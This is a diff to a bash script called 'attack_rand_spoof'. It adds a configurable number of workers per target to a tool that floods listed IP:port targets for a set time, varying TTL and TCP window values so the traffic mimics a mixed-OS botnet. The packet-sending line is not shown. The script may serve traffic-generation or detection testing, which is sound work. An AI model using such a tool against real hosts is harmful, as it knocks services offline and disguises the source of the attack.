@@ -6,11 +6,12 @@
 # mode varied: each worker uses its own TTL and window size, the way a botnet
 #              of different operating systems and hop counts would look.
 #
-# Usage: ./attack_rand_spoof [targets_file] [duration_seconds] [fixed|varied]
+# Usage: ./attack_rand_spoof [targets_file] [duration_seconds] [fixed|varied] [workers_per_target]
 
 TARGETS_FILE="${1:-/root/targets.txt}"
 DURATION="${2:-150}"
 MODE="${3:-varied}"
+WORKERS="${4:-3}"
 
 mapfile -t TARGETS < "$TARGETS_FILE"
 TTLS=(32 48 53 57 64 109 117 121 128 245)
@@ -21,7 +22,7 @@ i=0
 for target in "${TARGETS[@]}"; do
     dst_ip="${target%%:*}"
     dst_port="${target##*:}"
-    for w in 1 2 3; do
+    for w in $(seq 1 "$WORKERS"); do
         if [ "$MODE" = fixed ]; then
             ttl=64; win=29200
         else
